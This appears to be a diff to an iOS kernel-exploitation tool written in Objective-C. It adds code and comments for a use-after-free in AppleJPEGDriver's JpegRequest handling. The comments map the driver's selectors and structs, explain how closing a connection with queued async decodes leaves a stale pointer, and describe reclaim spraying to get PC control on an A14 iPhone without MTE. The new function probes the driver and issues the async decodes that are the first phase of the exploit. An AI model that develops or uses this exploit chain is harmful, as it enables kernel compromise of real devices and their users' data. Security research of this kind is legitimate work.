@@ -1420,6 +1420,184 @@ NSString *ModAKSHandleCapture(void) {
     return out;
 }
 
+// ---- AppleJPEGDriver decode ABI + the JpegRequest UAF ----------------------
+// The public CVE-2026-20687 PoC gives the real dispatch table and struct,
+// which explains our earlier dead end: we were feeding a 4096-byte filler
+// buffer into sel=4, which indeed takes structIn=0x1000 - but the DECODER is
+// sel=1 with an 88-byte struct.  Our 4096-byte probe of sel=4 therefore
+// exercised the wrong selector entirely.
+//
+//   dispatch table (IOUserClient2022, 10 entries):
+//     0 getTarget (no args)          5 ??? (structIn=0x1000)
+//     1 decode    (structIn=0x58)    6 async decode (structIn=0xDA0)
+//     2 query     (no args)          7 async encode (structIn=0xDA0)
+//     3 encode    (structIn=0x58)    8 privileged (structIn=4)
+//     4 ???       (structIn=0x1000)  9 privileged (no args)
+//
+//   AppleJPEGDriverIOStruct (0x58):
+//     +0x00 sourceID   +0x08 destID     +0x14 width    +0x18 height
+//     +0x20 flags(bit0=progressive)     +0x2C subsampling(0=444,1=422,3=420,4=411)
+//     +0x30 asyncToken (non-zero = driver-internal async)  +0x48 codecID
+//     +0x4C outWidth   +0x50 outHeight
+//
+//   JpegRequest (0x440, zone/pool-allocated):
+//     +0x00 task_t    <- *(*(req+0)+40)() = PC control
+//     +0x08 IOUserClient*
+//     +0x78 queue link node (enqueued at driver self+192)
+//     +0x80 self-ptr  <- first UAF read
+//     +0x310 flags byte <- second UAF read
+//
+//   Trigger: submit N async decodes (sel=1, asyncToken != 0) on a connection,
+//   then IOServiceClose.  terminatePhase1 sets isInactive BEFORE the command
+//   gate, so finish_io_gated skips taggedRelease and the freed JpegRequest's
+//   pointer stays in the queue at driver self+192.  A later HW completion walks
+//   the stale queue and dereferences it.
+//
+//   On A19 Pro MTE turns that read into a tag-check fault.  On A14 (iPhone 12
+//   mini) there is NO MTE, so the read succeeds - and a reclaim spray makes the
+//   freed slot attacker-controlled, which is how *(*(req+0)+40)() becomes PC
+//   control.  That is the reason this device and this bug are the target.
+
+typedef struct __attribute__((packed)) {
+    uint32_t sourceID;    // +0x00 source IOSurface ID (JPEG data)
+    uint32_t inSize;      // +0x04 JPEG input file size
+    uint32_t destID;      // +0x08 dest IOSurface ID (pixel output)
+    uint32_t outSize;     // +0x0C output buffer size
+    uint32_t field10;     // +0x10
+    uint32_t width;       // +0x14
+    uint32_t height;      // +0x18
+    uint32_t field1C;     // +0x1C
+    uint8_t  flags;       // +0x20 bit0=progressive
+    uint8_t  pad21[3];
+    uint32_t xOffset;     // +0x24
+    uint32_t yOffset;     // +0x28
+    uint32_t subsampling; // +0x2C 0=444 1=422 3=420 4=411
+    uint64_t asyncToken;  // +0x30 non-zero = driver-internal async
+    uint64_t asyncToken2; // +0x38
+    uint64_t field40;     // +0x40
+    uint32_t codecID;     // +0x48
+    uint32_t outWidth;    // +0x4C
+    uint32_t outHeight;   // +0x50
+    uint32_t field54;     // +0x54
+} JPEGIOStruct;
+
+_Static_assert(sizeof(JPEGIOStruct) == 0x58, "JPEGIOStruct must be 88 bytes");
+
+static IOSurfaceRef jpegMakeSrc(NSData *data) {
+    size_t len = data.length;
+    size_t allocLen = (len + 0x3FFF) & ~0x3FFFUL;
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth:           @(allocLen),
+        (id)kIOSurfaceHeight:          @1,
+        (id)kIOSurfaceBytesPerElement: @1,
+        (id)kIOSurfacePixelFormat:     @0x20202020,
+    };
+    IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!s) return NULL;
+    IOSurfaceLock(s, 0, NULL);
+    memcpy(IOSurfaceGetBaseAddress(s), data.bytes, data.length);
+    IOSurfaceUnlock(s, 0, NULL);
+    return s;
+}
+
+static IOSurfaceRef jpegMakeDst(uint32_t w, uint32_t h) {
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth:           @(w),
+        (id)kIOSurfaceHeight:          @(h),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat:     @0x42475241,   // 'BGRA'
+    };
+    return IOSurfaceCreate((__bridge CFDictionaryRef)props);
+}
+
+// Phase A: does the decode ABI even work on THIS device?  Everything else
+// depends on sel=1 accepting an 88-byte struct with real surfaces.
+NSString *ModJPEGABI(void) {
+    NSMutableString *out = [NSMutableString string];
+    io_connect_t c = 0;
+    int r = openUserClient("AppleJPEGDriver", 0, &c);
+    if (r != 0) { [out appendFormat:@"AppleJPEGDriver: not openable (kr=%#x)\n", r]; return out; }
+    [out appendString:@"AppleJPEGDriver type=0: OPEN - ABI validation\n"];
+
+    // every selector, with the struct size the dispatch table declares
+    struct { uint32_t sel; size_t n; } d[] = {
+        {0, 0}, {1, 0x58}, {2, 0}, {3, 0x58}, {4, 0x1000}, {5, 0x1000},
+        {6, 0xDA0}, {7, 0xDA0}, {8, 4}, {9, 0}, {10, 0}
+    };
+    for (int i = 0; i < 11; i++) {
+        size_t n = d[i].n;
+        uint8_t *buf = n ? (uint8_t *)calloc(1, n) : NULL;
+        size_t outn = n ? n : 0;
+        uint8_t *ob = n ? (uint8_t *)calloc(1, n) : NULL;
+        kern_return_t kr = IOConnectCallStructMethod(c, d[i].sel, buf, n, ob, &outn);
+        [out appendFormat:@"  sel=%2u struct=%4zu B -> kr=%#x out=%zu B\n",
+            d[i].sel, n, kr, outn];
+        if (buf) free(buf);
+        if (ob) free(ob);
+    }
+
+    // now a real decode: 64x64 red JPEG, source + dest surfaces
+    const uint32_t W = 64, H = 64;
+    UIGraphicsBeginImageContext(CGSizeMake(W, H));
+    [[UIColor redColor] setFill];
+    UIRectFill(CGRectMake(0, 0, W, H));
+    UIImage *img = UIGraphicsGetImageFromCurrentImageContext();
+    UIGraphicsEndImageContext();
+    NSData *jpeg = UIImageJPEGRepresentation(img, 0.9);
+    if (!jpeg) { [out appendString:@"JPEG generation failed\n"]; IOServiceClose(c); return out; }
+    [out appendFormat:@"test JPEG: %lu bytes\n", (unsigned long)jpeg.length];
+
+    IOSurfaceRef src = jpegMakeSrc(jpeg);
+    IOSurfaceRef dst = jpegMakeDst(W, H);
+    if (!src || !dst) {
+        [out appendFormat:@"surface creation failed (src=%p dst=%p)\n", src, dst];
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        IOServiceClose(c);
+        return out;
+    }
+    uint32_t srcID = IOSurfaceGetID(src), dstID = IOSurfaceGetID(dst);
+    [out appendFormat:@"srcID=%u dstID=%u\n", srcID, dstID];
+
+    JPEGIOStruct in, o;
+    // sync decode
+    memset(&in, 0, sizeof in);
+    in.sourceID = srcID; in.inSize = (uint32_t)jpeg.length;
+    in.destID = dstID;   in.outSize = W * H * 4;
+    in.width = W; in.height = H; in.subsampling = 0;
+    size_t os = sizeof o;
+    kern_return_t kr = IOConnectCallStructMethod(c, 1, &in, sizeof in, &o, &os);
+    [out appendFormat:@"sel=1 sync decode (444) -> kr=%#x out=%zu B\n", kr, os];
+
+    // async decode - the token is what makes the driver keep the request queued
+    memset(&in, 0, sizeof in);
+    in.sourceID = srcID; in.inSize = (uint32_t)jpeg.length;
+    in.destID = dstID;   in.outSize = W * H * 4;
+    in.width = W; in.height = H; in.outWidth = W; in.outHeight = H;
+    in.subsampling = 3; in.asyncToken = 0x4141;
+    os = sizeof o;
+    kr = IOConnectCallStructMethod(c, 1, &in, sizeof in, &o, &os);
+    [out appendFormat:@"sel=1 async decode (420, token=0x4141) -> kr=%#x\n", kr];
+
+    // sel=6 is the explicitly-async decode with a 0xDA0 struct
+    uint8_t *big = (uint8_t *)calloc(1, 0xDA0);
+    if (big) {
+        JPEGIOStruct *b = (JPEGIOStruct *)big;
+        b->sourceID = srcID; b->inSize = (uint32_t)jpeg.length;
+        b->destID = dstID;   b->outSize = W * H * 4;
+        b->width = W; b->height = H; b->outWidth = W; b->outHeight = H;
+        b->subsampling = 3; b->asyncToken = 0x4142;
+        size_t bo = 0xDA0;
+        kr = IOConnectCallStructMethod(c, 6, big, 0xDA0, big, &bo);
+        [out appendFormat:@"sel=6 async decode (0xDA0) -> kr=%#x out=%zu B\n", kr, bo];
+        free(big);
+    }
+    CFRelease(src); CFRelease(dst);
+    IOServiceClose(c);
+    [out appendString:@"ABI validation done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -1467,6 +1645,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"aks oob"])             return ModAKSOOBProbe();
     if ([name hasPrefix:@"aks captured"])        return ModAKSOOBCaptured();
     if ([name hasPrefix:@"aks handle capture"])  return ModAKSHandleCapture();
+    if ([name hasPrefix:@"jpeg abi"])            return ModJPEGABI();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
